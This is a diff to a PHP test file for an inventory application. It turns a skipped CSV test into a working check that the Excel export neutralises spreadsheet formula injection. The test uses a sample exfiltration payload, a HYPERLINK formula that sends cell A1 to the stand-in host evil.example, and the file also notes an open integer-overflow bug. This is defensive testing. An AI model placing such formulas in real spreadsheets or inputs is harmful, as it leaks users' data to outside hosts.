@@ -12,6 +12,8 @@ use App\Models\StorageLocations;
 use App\Models\Suppliers;
 use App\Models\User;
 use Livewire\Livewire;
+use PhpOffice\PhpSpreadsheet\Cell\DataType;
+use PhpOffice\PhpSpreadsheet\IOFactory;
 
 beforeEach(function () {
     $this->user = User::factory()->create();
@@ -55,23 +57,44 @@ test('a count correction cannot set a batch to an absurd quantity', function () 
         ->and($this->batch->fresh()->remaining_qty)->toBe(80);
 })->skip('Open: adjustment (and receiving) quantities have no upper bound; a crafted value overflows the 32-bit integer column on MySQL/Postgres.');
 
-test('the transaction CSV export neutralises spreadsheet formulas', function () {
+test('the transaction Excel export neutralises spreadsheet formulas', function () {
+    $payload = '=HYPERLINK("https://evil.example/?d="&A1,"Open")';
+
     Livewire::test(AdjustmentCreateForm::class)
         ->set('form.type', AdjustmentType::Damage->value)
         ->set('form.batch_id', $this->batch->id)
         ->set('form.quantity', 1)
-        ->set('form.reason', '=HYPERLINK("https://evil.example/?d="&A1,"Open")')
+        ->set('form.reason', $payload)
         ->set('form.approved_by', 'Mark Supervisor')
         ->call('save')
         ->assertHasNoErrors();
 
-    $response = Livewire::withoutLazyLoading()->test(TransactionHistory::class)
-        ->call('export')
+    $component = Livewire::withoutLazyLoading()->test(TransactionHistory::class)
+        ->call('exportXlsx')
         ->assertFileDownloaded();
 
-    $csv = $response->effects['download']['content'] ?? '';
-    $csv = base64_decode($csv, true) ?: $csv;
+    $path = tempnam(sys_get_temp_dir(), 'txn');
+    file_put_contents($path, base64_decode($component->effects['download']['content']));
 
-    expect($csv)->toContain('HYPERLINK')
-        ->and($csv)->not->toMatch('/(^|,)"?=HYPERLINK/m');
-})->skip('Open: TransactionHistory::export() writes user-typed text (adjustment reason, names, batch numbers) without escaping leading = + - @, so it runs as a formula in Excel.');
+    $workbook = IOFactory::createReader('Xlsx')->load($path);
+    @unlink($path);
+
+    $cells = [];
+
+    foreach ($workbook->getAllSheets() as $sheet) {
+        foreach ($sheet->getCellCollection()->getCoordinates() as $coordinate) {
+            $cell = $sheet->getCell($coordinate);
+
+            if (str_contains((string) $cell->getValue(), 'HYPERLINK')) {
+                $cells[] = $cell;
+            }
+        }
+    }
+
+    expect($cells)->not->toBeEmpty();
+
+    foreach ($cells as $cell) {
+        expect($cell->getDataType())->toBe(DataType::TYPE_STRING)
+            ->and((string) $cell->getValue())->not->toStartWith('=');
+    }
+});
